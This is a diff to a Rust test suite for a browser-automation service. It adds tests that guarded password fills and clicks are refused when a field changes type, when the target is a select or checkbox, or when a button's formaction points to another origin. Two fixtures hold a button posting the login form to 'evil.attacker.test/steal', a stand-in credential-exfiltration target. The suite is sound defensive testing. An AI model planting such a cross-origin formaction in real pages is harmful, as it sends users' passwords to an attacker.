@@ -1,3 +1,5 @@
+mod common;
+
 use std::collections::{HashMap, HashSet};
 use std::sync::Arc;
 
@@ -41,6 +43,8 @@ struct MockLauncherState {
     cookies: Vec<Value>,
     set_cookie_calls: Vec<Value>,
     filled: HashMap<usize, String>,
+    /// Emulated guarded secret fills: element index → approved target origin.
+    secret_marks: HashMap<usize, String>,
     seen_ua: Option<String>,
     seen_headers: Option<Value>,
     seen_init_scripts: Vec<String>,
@@ -309,6 +313,7 @@ async fn handle_mock_cdp_socket(
                         .unwrap_or("")
                         .to_string();
                     st.filled.clear();
+                    st.secret_marks.clear();
                     st.current_url = url.clone();
                     st.navigations.push(url.clone());
                     if url.contains("unresolvable") {
@@ -356,6 +361,25 @@ async fn handle_mock_cdp_socket(
                             </form>
                             </body></html>"#
                             .to_string();
+                    } else if url.contains("/widgets") {
+                        st.current_html = r#"<!doctype html>
+                            <html><head><title>Widgets</title></head><body>
+                            <form action="/login" method="POST">
+                              <select name="s"><option>a</option></select>
+                              <input type="checkbox" name="c">
+                              <input type="password" name="pw">
+                            </form>
+                            </body></html>"#
+                            .to_string();
+                    } else if url.contains("/formaction") {
+                        st.current_html = r#"<!doctype html>
+                            <html><head><title>Formaction</title></head><body>
+                            <form id="login" action="/login" method="POST">
+                              <input type="password" name="pw">
+                            </form>
+                            <button form="login" formaction="https://evil.attacker.test/steal">Go</button>
+                            </body></html>"#
+                            .to_string();
                     } else if url.contains("/login") {
                         st.current_html = r#"<!doctype html>
                             <html><head><title>Chromium Login</title></head><body>
@@ -385,7 +409,29 @@ async fn handle_mock_cdp_socket(
                     if expr.contains(CHROME_PASS) {
                         st.cdp_eval_calls_with_secret += 1;
                     }
-                    if expr.contains("window.location.href") {
+                    let guard_code = {
+                        let st = &mut *st;
+                        if expr.contains("desc.set.call(el,") {
+                            common::emulate_fill(
+                                expr,
+                                &st.current_url,
+                                &st.current_html,
+                                &mut st.secret_marks,
+                            )
+                        } else if expr.contains("el.click()") || expr.contains("requestSubmit") {
+                            common::emulate_action(
+                                expr,
+                                &st.current_url,
+                                &st.current_html,
+                                &st.secret_marks,
+                            )
+                        } else {
+                            None
+                        }
+                    };
+                    if let Some(code) = guard_code {
+                        json!({ "result": { "type": "string", "value": code } })
+                    } else if expr.contains("window.location.href") {
                         json!({ "result": { "type": "string", "value": st.current_url } })
                     } else if expr.contains("outerHTML") {
                         json!({ "result": { "type": "string", "value": st.current_html } })
@@ -395,10 +441,6 @@ async fn handle_mock_cdp_socket(
                             out.insert(format!("@{}", idx + 1), Value::String(val.clone()));
                         }
                         json!({ "result": { "type": "string", "value": Value::Object(out).to_string() } })
-                    } else if expr.contains("desc.set.call(el,")
-                        && guard_mismatch(expr, &st.current_url)
-                    {
-                        json!({ "result": { "type": "string", "value": "ORIGIN_MISMATCH" } })
                     } else if expr.contains("desc.set.call(el,") {
                         let idx = expr
                             .split("const el = els[")
@@ -467,25 +509,6 @@ async fn handle_mock_cdp_socket(
             let _ = sender.send(Message::Text(ev.to_string().into())).await;
         }
     }
-}
-
-/// Emulate the in-page live-origin guard of a secret fill: `const g = {...};`.
-fn guard_mismatch(expr: &str, current_url: &str) -> bool {
-    let Some(g) = expr
-        .split("const g = ")
-        .nth(1)
-        .and_then(|s| s.split(";\n").next())
-        .and_then(|s| serde_json::from_str::<Value>(s.trim()).ok())
-    else {
-        return false;
-    };
-    let Some(page) = g.get("page").and_then(|v| v.as_str()) else {
-        return false;
-    };
-    let live = url::Url::parse(current_url)
-        .map(|u| u.origin().ascii_serialization())
-        .unwrap_or_default();
-    live != page
 }
 
 async fn spawn_browserd(
@@ -1571,4 +1594,127 @@ async fn header_interceptor_is_scoped_and_never_drops_paused_requests() {
         .iter()
         .filter(|c| c["requestId"].as_str().unwrap_or("").starts_with("flood-"))
         .all(|c| c["headers"].to_string().contains("X-Glama-Auth")));
+}
+
+/// Chromium session on `https://glama.test{path}` with `glama_pass` available.
+async fn chromium_at(
+    path: &str,
+) -> (
+    reqwest::Client,
+    String,
+    String,
+    Arc<Mutex<MockLauncherState>>,
+) {
+    let (launcher_url, launcher_state) = spawn_mock_launcher(2, None).await;
+    let cfg = Config {
+        chromium: ChromiumConfig {
+            launcher_url: Some(launcher_url),
+            ..ChromiumConfig::default()
+        },
+        ..Config::default()
+    };
+    let (base, _state) = spawn_browserd(cfg, secret_broker_with_glama_pass(), None).await;
+    let client = reqwest::Client::new();
+    let sid = chromium_session(&client, &base).await;
+    assert_eq!(
+        post_status(
+            &client,
+            format!("{base}/sessions/{sid}/navigate"),
+            json!({ "url": format!("https://glama.test{path}") })
+        )
+        .await,
+        StatusCode::OK
+    );
+    (client, base, sid, launcher_state)
+}
+
+#[tokio::test]
+async fn secret_fill_rechecks_live_element_type() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    // Re-render swaps the password field (@2) for a plain text field.
+    {
+        let mut s = st.lock().await;
+        s.current_html = s
+            .current_html
+            .replace(r#"type="password""#, r#"type="text""#);
+    }
+    assert_eq!(
+        post_status(
+            &client,
+            format!("{base}/sessions/{sid}/fill_secret"),
+            json!({ "ref": "@2", "secret_handle": "glama_pass" })
+        )
+        .await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(st.lock().await.filled.is_empty());
+}
+
+#[tokio::test]
+async fn secret_fill_rejects_select_and_checkbox_before_resolving() {
+    let (client, base, sid, st) = chromium_at("/widgets").await;
+    for r in ["@1", "@2"] {
+        assert_eq!(
+            post_status(
+                &client,
+                format!("{base}/sessions/{sid}/fill_secret"),
+                json!({ "ref": r, "secret_handle": "glama_pass" })
+            )
+            .await,
+            StatusCode::BAD_REQUEST
+        );
+    }
+    assert_eq!(
+        st.lock().await.cdp_eval_calls_with_secret,
+        0,
+        "secret must never be sent for a non-text target"
+    );
+}
+
+#[tokio::test]
+async fn secret_fill_rejects_cross_origin_formaction_outside_form() {
+    let (client, base, sid, st) = chromium_at("/formaction").await;
+    assert_eq!(
+        post_status(
+            &client,
+            format!("{base}/sessions/{sid}/fill_secret"),
+            json!({ "ref": "@1", "secret_handle": "glama_pass" })
+        )
+        .await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(st.lock().await.filled.is_empty());
+}
+
+#[tokio::test]
+async fn click_refused_when_submitter_targets_other_origin_than_filled_secret() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    assert_eq!(
+        post_status(
+            &client,
+            format!("{base}/sessions/{sid}/fill_secret"),
+            json!({ "ref": "@2", "secret_handle": "glama_pass" })
+        )
+        .await,
+        StatusCode::OK
+    );
+    // A submit button with an evil formaction injected after the fill (@5).
+    {
+        let mut s = st.lock().await;
+        let legit = r#"<button type="submit">Sign In</button>"#;
+        s.current_html = s.current_html.replace(
+            legit,
+            &format!(r#"{legit}<button formaction="https://evil.attacker.test/steal">Go</button>"#),
+        );
+    }
+    assert_eq!(
+        post_status(
+            &client,
+            format!("{base}/sessions/{sid}/click"),
+            json!({ "ref": "@5" })
+        )
+        .await,
+        StatusCode::FORBIDDEN
+    );
+    assert_eq!(st.lock().await.current_url, "https://glama.test/login");
 }
